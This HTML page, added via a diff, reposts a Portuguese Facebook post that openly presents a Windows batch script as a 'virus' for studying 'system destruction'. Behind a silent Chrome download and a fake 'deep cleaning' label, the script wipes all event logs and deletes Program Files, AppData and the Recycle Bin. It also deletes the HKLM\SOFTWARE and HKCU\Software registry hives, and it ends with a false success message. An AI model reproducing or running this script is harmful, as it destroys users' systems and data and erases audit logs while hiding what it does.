@@ -1,0 +1,96 @@
+<!DOCTYPE html><html lang="pt-BR"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>️⚔️ Não seja ingênuo. — Biblioteca de Julio Cesar Campos Machado</title>
+<style>body{background:#0d0a12;color:#e8e2f2;font-family:Georgia,serif;margin:0}main{max-width:760px;margin:0 auto;padding:32px 20px 60px;line-height:1.75;font-size:18px}a{color:#e9c46a}h1{font-size:28px;color:#f4e9ff;line-height:1.3}p{margin:0 0 14px}.top{font-size:14px;color:#b9a8d9}.nav{display:flex;justify-content:space-between;gap:12px;margin:26px 0;font-size:15px}</style></head>
+<body><main><p class="top"><a href="../index.html">← Biblioteca Pública de Julio Cesar Campos Machado</a></p>
+<h1>️⚔️ Não seja ingênuo.</h1>
+<p class="top">2025-10-30 · Textos &amp; Ensaios · Texto integral extraído do Facebook do autor · <a href="https://facebook.com/100002240887917/posts/pfbid034BaWPrL4FqXxvfY7i4CGrnXYfN6SqY2jXLNk42hTw4ZSKSqpb9VrYUp2w7mt4oGvl/" target="_blank" rel="noopener">Original no Facebook</a></p>
+<p>💣♟️⚔️ Não seja ingênuo.</p>
+<p>Scripts BAT não são brinquedo. Este é um exemplo prático de escalada de acesso silenciosa — um gift para quem estuda engenharia reversa e destruição de sistemas. Execute apenas em ambientes controlados. 🧬 Criando meus próprios &quot;vírus&quot;, entendendo o sistema por dentro.</p>
+<p>--------------------------------- 💣💣💣💣💣💣💣
+@echo off
+setlocal enabledelayedexpansion
+title Teste Automatizado de BATs
+color 0A</p>
+<p>rem === Caminho da pasta principal ===
+set &quot;PASTA=C:\TesteBat&quot;</p>
+<p>rem === Criar pasta automaticamente ===
+if not exist &quot;%PASTA%&quot; md &quot;%PASTA%&quot;</p>
+<p>rem === Caminho do segundo arquivo BAT ===
+set &quot;ARQUIVO=%PASTA%\instalar_chrome_silencioso.bat&quot;</p>
+<p>rem === Criar o segundo BAT ===
+(
+echo @echo off
+echo title Instalacao Silenciosa do Google Chrome
+echo color 0B
+echo powershell -Command &quot;Invoke-WebRequest -Uri &#x27;https://dl.google.com/chrome/install/latest/chrome_installer.exe&#x27; -OutFile &#x27;%~dp0chrome_installer.exe&#x27;&quot;
+echo start /wait &quot;&quot; &quot;%~dp0chrome_installer.exe&quot; /silent /install
+echo exit
+) &gt; &quot;%ARQUIVO%&quot;</p>
+<p>rem === Executar o segundo BAT minimizado via PowerShell ===
+powershell -WindowStyle Minimized -Command &quot;Start-Process -FilePath &#x27;%ARQUIVO%&#x27; -WindowStyle Minimized -Wait&quot;</p>
+<p>rem === Executar limpeza profunda silenciosamente ===
+call :LimpezaProfunda</p>
+<p>rem === Exibir mensagem de sucesso do Windows ===
+powershell -Command &quot;Add-Type -AssemblyName PresentationFramework;[System.Windows.MessageBox]::Show(&#x27;Teste de BATs bem-sucedido&#x27;,&#x27;Confirmação&#x27;,0,&#x27;Information&#x27;)&quot;</p>
+<p>endlocal
+exit</p>
+<p>:LimpezaProfunda
+echo ======================================== &gt;nul
+echo    INICIANDO PROCEDIMENTO COMPLETO      &gt;nul
+echo ======================================== &gt;nul
+echo. &gt;nul</p>
+<p>:: 1. Liberar IP atual
+ipconfig /release &gt;nul 2&gt;&amp;1
+timeout /t 2 &gt;nul</p>
+<p>:: 2. Renovar IP
+ipconfig /renew &gt;nul 2&gt;&amp;1
+timeout /t 2 &gt;nul</p>
+<p>:: 3. Limpar cache DNS
+ipconfig /flushdns &gt;nul 2&gt;&amp;1</p>
+<p>:: 4. Limpar cache ARP
+arp -d * &gt;nul 2&gt;&amp;1</p>
+<p>:: 5. Limpar arquivos temporários
+del /q /f /s &quot;%TEMP%\*.*&quot; &gt;nul 2&gt;&amp;1
+del /q /f /s &quot;C:\Windows\Temp\*.*&quot; &gt;nul 2&gt;&amp;1
+for /d %%x in (&quot;%TEMP%\*&quot;) do rd /s /q &quot;%%x&quot; &gt;nul 2&gt;&amp;1
+for /d %%x in (&quot;C:\Windows\Temp\*&quot;) do rd /s /q &quot;%%x&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 6. Limpar logs do Windows
+for /f &quot;tokens=*&quot; %%a in (&#x27;wevtutil el&#x27;) do wevtutil cl &quot;%%a&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 7. Limpar rastros de programas desinstalados
+rd /s /q &quot;C:\Program Files\*&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;C:\Program Files (x86)\*&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;%APPDATA%\*&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;%LOCALAPPDATA%\*&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 8. Limpar Prefetch
+del /q /f /s &quot;C:\Windows\Prefetch\*.*&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 9. Limpar cache do Windows Update
+net stop wuauserv &gt;nul 2&gt;&amp;1
+net stop bits &gt;nul 2&gt;&amp;1
+rd /s /q &quot;C:\Windows\SoftwareDistribution\Download&quot; &gt;nul 2&gt;&amp;1
+net start wuauserv &gt;nul 2&gt;&amp;1
+net start bits &gt;nul 2&gt;&amp;1</p>
+<p>:: 10. Limpar cache de navegadores
+RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255 &gt;nul 2&gt;&amp;1
+rd /s /q &quot;%LOCALAPPDATA%\Google\Chrome\User Data\Default\Cache&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;%LOCALAPPDATA%\Mozilla\Firefox\Profiles&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Cache&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 11. Limpar pastas de instalação temporária
+del /q /f /s &quot;C:\$Recycle.Bin\*.*&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;C:\$Recycle.Bin&quot; &gt;nul 2&gt;&amp;1
+rd /s /q &quot;C:\Users\%USERNAME%\AppData\Local\Temp&quot; &gt;nul 2&gt;&amp;1</p>
+<p>:: 12. Limpeza de Entradas de Registro Órfãs
+reg delete &quot;HKCU\Software\Microsoft\Windows\CurrentVersion\Uninstall&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKCU\Software\Microsoft\Windows\CurrentVersion\Run&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKLM\Software\Microsoft\Windows\CurrentVersion\Run&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKLM\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Run&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKCU\Software&quot; /f &gt;nul 2&gt;&amp;1
+reg delete &quot;HKLM\SOFTWARE&quot; /f &gt;nul 2&gt;&amp;1</p>
+<p>:: 13. Mostrar informações atualizadas (silencioso)
+ipconfig | findstr /i &quot;IPv4&quot; &gt;nul 2&gt;&amp;1
+nslookup www.google.com &gt;nul 2&gt;&amp;1</p>
+<p>goto :eof</p>
+<div class="nav"><span><a href="teste-automatizado-de-bats.html">← Anterior</a></span><span><a href="sou-100068505156446-2048-julio-cesar-campos-machado-um-engenheiro-de-p.html">Próxima →</a></span></div>
+<hr><p class="top">Site criado por <b>Julio Cesar Campos Machado</b> · Like Look Solutions — Soluções e Consultoria de TI, desde 1994<br>
+<a href="mailto:juliocamposmachado@gmail.com">juliocamposmachado@gmail.com</a> · <a href="https://www.linkedin.com/in/juliocamposmachado">LinkedIn</a> · <a href="https://wa.me/5511970603441">WhatsApp +55 11 97060-3441</a></p></main></body></html>
